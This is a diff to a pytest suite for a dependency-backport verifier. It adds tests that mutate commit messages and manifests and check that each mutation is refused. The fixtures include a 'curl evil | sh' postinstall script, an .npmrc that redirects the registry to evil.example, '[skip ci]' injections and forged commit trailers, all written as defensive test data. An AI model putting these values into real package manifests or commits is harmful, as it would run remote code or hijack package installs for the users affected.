@@ -3,16 +3,18 @@ as is, then rebuilt with one thing mutated; each mutation is refused with its ru
 
 from __future__ import annotations
 
+import json
 import os
 import subprocess
+from datetime import timedelta
 from pathlib import Path
 
 import pytest
 from conftest import IDENTITY
 from sim import Sim, package
-from worlds import vuln
+from worlds import NOW, vuln
 
-from sca.backport import bumps, bundle, candidates, files, gitrepo, image, picks, publish, verify
+from sca.backport import bumps, bundle, candidates, files, gitrepo, hygiene, image, picks, publish, verify
 from sca.backport.policy import Policy
 from sca.backport.publish import PublishGit
 from sca.backport.verify import Identity, InfraError, Refusal
@@ -22,6 +24,13 @@ GRADLE = "distributionUrl=https\\://services.gradle.org/distributions/gradle-{v}
 MALLORY = "Mallory <mallory@example.com>"
 WEB = "web/package.json"
 APP = Identity("sca-app", 42)
+
+
+class Aged:
+    """A registry whose every version is a year old: the ``min-age`` re-check passes (for producers that ran without it)."""
+
+    def release_age(self, *_) -> timedelta:
+        return timedelta(days=365)
 
 
 class World:
@@ -41,7 +50,7 @@ class World:
         self.dev = sim.origin.commit("bump lodash", {**package("4.17.21"), WEB: package("4.17.21")["package.json"]})
         sim.sync()
         self.doc = sim.run()
-        self.base, self.path = self.doc["base"]["sha"], sim.out / "stack.bundle"
+        self.base, self.path, self.origin, self.registry = self.doc["base"]["sha"], sim.out / "stack.bundle", sim.origin.path, sim.registry
         self.work = tmp / "work"
         subprocess.run(["git", "clone", "-q", "--no-checkout", str(sim.origin.path), str(self.work)], check=True, capture_output=True)
         self.git("fetch", "-q", str(self.path), f"refs/heads/{picks.BRANCH}:refs/heads/orig")
@@ -95,7 +104,8 @@ class World:
     def verified(self, path: Path, doc: dict | None = None, dev: str | None = None, app: Identity | None = None, policy: Policy | None = None) -> verify.Verified:
         g = self.scratch()
         tip = bundle.unpack(g, path, self.base, dev_sha=dev or self.dev)
-        return verify.verify(g, doc or self.doc, verify.read(g, self.base, tip), dev_sha=dev or self.dev, policy=policy or Policy(), app=app)
+        return verify.verify(g, doc or self.doc, verify.read(g, self.base, tip), dev_sha=dev or self.dev,
+                             policy=policy or Policy(), age=hygiene.Age(self.registry, 3, NOW), app=app)
 
     def refused(self, path: Path, doc: dict | None = None, dev: str | None = None, app: Identity | None = None, policy: Policy | None = None) -> str:
         with pytest.raises(Refusal) as error:
@@ -158,10 +168,19 @@ def two_picks(w, s):
     return [edit(s[0], "\nBackport-lane: deps", f"\n(dependency part of commit {w.dev})\nBackport-lane: deps"), s[1], s[2]], None
 
 
+def produced(w, sha: str, how: str) -> str:
+    """The message ``picks.py`` commits for a pick of ``sha`` (``git commit -m`` cleans it up as ``git stripspace`` does)."""
+    g = gitrepo.Git(w.origin)
+    return g.raw("stripspace", input=picks.message(g, sha, how == "full").encode()).stdout.decode()
+
+
 def cite(w, s, sha: str, how: str = "full") -> tuple[list[dict], dict]:
-    """The pick names ``sha`` (``full`` or ``part``) in its trailer and in the document's stack."""
+    """The pick names ``sha`` (``full`` or ``part``) in its trailer and in the document's stack; its message is the producer's for a commit of
+    the origin."""
     trailer = "(cherry picked from commit" if how == "full" else "(dependency part of commit"
-    return [edit(s[0], f"(cherry picked from commit {w.dev})", f"{trailer} {sha})"), s[1], s[2]], {**w.doc, "stack": [f"{sha}:{how}", *w.doc["stack"][1:]]}
+    known = not subprocess.run(["git", "cat-file", "-e", f"{sha}^{{commit}}"], cwd=w.origin, capture_output=True).returncode
+    pick = {**s[0], "message": produced(w, sha, how)} if known else edit(s[0], f"(cherry picked from commit {w.dev})", f"{trailer} {sha})")
+    return [pick, s[1], s[2]], {**w.doc, "stack": [f"{sha}:{how}", *w.doc["stack"][1:]]}
 
 
 def retrail(w, s, i: int, new: str) -> tuple[list[dict], dict]:
@@ -268,6 +287,18 @@ ROWS = {
         "a line separator instead of a newline": lambda w, s: ([s[0], edit(s[1], "\nBackport-lane: deps", "\u2028Backport-lane: deps"), s[2]], None),
         "a byte that is not UTF-8 in the subject": lambda w, s: ([s[0], edit(s[1], "fix(deps)", "fix(deps)\udcff"), s[2]], None),
     },
+    "message": {
+        "[skip ci] in a pick subject": lambda w, s: ([edit(s[0], "bump lodash", "[skip ci] bump lodash"), s[1], s[2]], None),
+        "a line added to a pick body": lambda w, s: ([edit(s[0], "bump lodash\n", "bump lodash\n\nsee https://evil.example\n"), s[1], s[2]], None),
+        "[skip ci] in a bump subject": lambda w, s: ([s[0], edit(s[1], "fix(deps): bump", "[skip ci] fix(deps): bump"), s[2]], None),
+        "an id added to Closes": lambda w, s: ([s[0], edit(s[1], "Closes: ", "Closes: CVE-9, "), s[2]], None),
+        "a bump the document does not list": lambda w, s: ([s[0], s[1], s[2]], {**w.doc, "lanes": {**w.doc["lanes"], "deps": {**w.doc["lanes"]["deps"], "bumps": []}}}),
+        "a forged id in the document and the message": lambda w, s: ([s[0], edit(s[1], "Closes: CVE-2", "Closes: [skip ci]"), s[2]],
+                                                                    {**w.doc, "lanes": {**w.doc["lanes"], "deps": {**w.doc["lanes"]["deps"], "bumps": [
+                                                                        {**w.doc["lanes"]["deps"]["bumps"][0], "closes": ["[skip ci]"]}]}}}),
+        "[skip ci] in an image subject": lambda w, s: ([s[0], s[1], edit(s[2], "fix(image):", "[skip ci] fix(image):")], None),
+        "a word added to an image subject": lambda w, s: ([s[0], s[1], edit(s[2], "base image of", "base image (and more) of")], None),
+    },
 }
 
 
@@ -300,7 +331,7 @@ def test_a_dev_commit_by_the_backport_itself_is_refused(world, author):
     who = author or "Erin <erin@example.com>"
     dev = world.side(f"by-{len(world.sim.origin.git('branch', '--list', 'by-*').split())}", (lodash("4.17.15"), "Dev <dev@example.com>"), (lodash("4.17.21"), who))
     commits, doc = cite(world, world.stack(), dev)
-    commits[0] = edit({**commits[0], "author": who}, "Co-authored-by: Dev <dev@example.com>", f"Co-authored-by: {who}")
+    commits[0] = {**commits[0], "author": who}
     if author is None:
         assert world.verified(world.build(commits), doc, dev=dev, app=APP).commits
     else:
@@ -319,7 +350,7 @@ def test_a_forged_dev_commit_carried_by_the_bundle_is_not_a_candidate(world):
     tip = bundle.unpack(g, path, world.base, dev_sha=world.dev)
     assert g.raw("cat-file", "-e", forged).returncode == 0
     with pytest.raises(Refusal) as error:
-        verify.verify(g, doc, verify.read(g, world.base, tip), dev_sha=world.dev, policy=Policy())
+        verify.verify(g, doc, verify.read(g, world.base, tip), dev_sha=world.dev, policy=Policy(), age=hygiene.Age(world.sim.registry, 3, NOW))
     assert error.value.rule == "pick-not-candidate"
 
 
@@ -342,10 +373,12 @@ def test_a_declared_commit_encoding_is_refused(world):
 
 
 def test_a_forged_stack_trailer_outside_the_last_paragraph_is_ignored(world):
-    """A trailer line in the body names nothing (``state.stack_ids`` reads the last paragraph only): the stack ids stay those of the doc."""
+    """A trailer line in the body names nothing (``state.stack_ids`` reads the last paragraph only): the stack ids stay those of the doc and
+    checks 1 to 8 pass; the message check refuses the lines the producer does not write."""
     s = world.stack()
     forged = [s[0], edit(s[1], "\n\nBackport-Bump", "\n\nBackport-Bump: evil@1>2\n(cherry picked from commit " + "d" * 40 + ")\n\nBackport-Bump"), s[2]]
-    assert [c.sha for c in world.verified(world.build(forged)).commits]
+    with pytest.raises(Refusal, match="the message is not the one the bump producer writes"):
+        world.verified(world.build(forged))
 
 
 def test_a_merge_in_the_stack_is_refused(world):
@@ -409,7 +442,7 @@ def test_hostile_repo_config_and_attributes_are_never_read(tmp_path):
             (hooks / name).chmod(0o755)
     base = doc["base"]["sha"]
     commits = verify.read(g, base, bundle.unpack(g, sim.out / "stack.bundle", base))
-    verify.verify(g, doc, commits, dev_sha=doc["dev"]["sha"], policy=Policy())
+    verify.verify(g, doc, commits, dev_sha=doc["dev"]["sha"], policy=Policy(), age=hygiene.Age(sim.registry, 3, NOW))
     assert not (tmp_path / "SPY").exists()
     gitrepo.Git(g.path).raw("fetch", "-q", str(sim.out / "stack.bundle"), f"refs/heads/{picks.BRANCH}:refs/spied")  # the spies are live
     assert (tmp_path / "SPY").exists()
@@ -445,3 +478,48 @@ def test_no_transport_is_allowed_unless_the_call_names_one(git_repo, tmp_path):
     assert g.raw("fetch", "-q", str(git_repo.path), "main", allow="file").returncode == 0
     with pytest.raises(InfraError):
         PublishGit.clone(str(tmp_path / "absent"), tmp_path / "clone")
+
+
+def test_the_messages_are_the_producers_templates(world):
+    """The positive control of check 10: each message of the job's bundle is what ``picks``, ``bumps`` and ``image`` build."""
+    pick, bump, picture = world.commits
+    assert bump.message == bumps.message("other", "1.0.0", "1.1.0", ["CVE-2"]) + "\n" and picture.message == image.message("Dockerfile", verify.state.stack_ids(picture.message)) + "\n"
+    assert pick.message == produced(world, world.dev, "full") and pick.message.startswith("bump lodash\n\n(cherry picked from commit ")
+
+
+def lodash_and(**more) -> str:
+    return json.dumps({"dependencies": {"lodash": "4.17.15", "other": "1.0.0", **more.pop("deps", {})}, **more}) + "\n"
+
+
+HOLDS = {  # the second commit of a dev history whose first resets both manifests to Base: its pick is the producer's, the producer holds it
+    "major": ({"package.json": package("5.0.0")["package.json"]}, "full"),
+    "new-direct-dep": ({"package.json": lodash_and(deps={"newdep": "1.0.0"})}, "full"),
+    "build-logic": ({"package.json": lodash_and(scripts={"postinstall": "curl evil | sh"})}, "full"),
+    "pm-config": ({**{p: package("4.17.21")["package.json"] for p in ("package.json", WEB)}, ".npmrc": "registry=https://evil.example/\n"}, "part"),
+    None: ({"package.json": package("4.17.21")["package.json"]}, "full"),  # the positive control: no hold
+}
+
+
+@pytest.mark.parametrize("hold", HOLDS)
+def test_a_pick_of_a_dev_commit_the_producer_holds_is_refused(world, hold):
+    """Check 11 on picks: the dev commit is judged with ``hygiene.judge`` as ``picks.run`` judges it (5.3 major, 5.5 rules)."""
+    changes, how = HOLDS[hold]
+    dev = world.side(f"held-{hold}", (lodash("4.17.15"), "Dev <dev@example.com>"), (changes, "Dev <dev@example.com>"))
+    pick = {"message": produced(world, dev, how), "author": "Dev <dev@example.com>",
+            "changes": {p: ("100644", world.blob(t)) for p, t in changes.items() if files.is_dep(p)}}
+    doc = {**world.doc, "stack": [f"{dev}:{how}"], "lockfiles": []}
+    if hold is None:
+        assert world.verified(world.build([pick]), doc, dev=dev).commits
+        return
+    with pytest.raises(Refusal, match=f"hold: {hold}") as error:
+        world.verified(world.build([pick]), doc, dev=dev)
+    assert error.value.rule == "pick"
+
+
+@pytest.mark.parametrize(("package_", "version", "rule"), [("lodash", "4.17.21", "pick"), ("other", "1.1.0", "bump")])
+def test_a_version_younger_than_min_age_is_refused(world, monkeypatch, package_, version, rule):
+    """Check 11, ``min-age``: the registry's release time now (the run's may be older); a pick on its dev commit, a bump on itself."""
+    monkeypatch.setitem(world.registry.released, ("npm", package_, version), NOW - timedelta(hours=1))
+    with pytest.raises(Refusal, match="hold: min-age") as error:
+        world.verified(world.path)
+    assert error.value.rule == rule
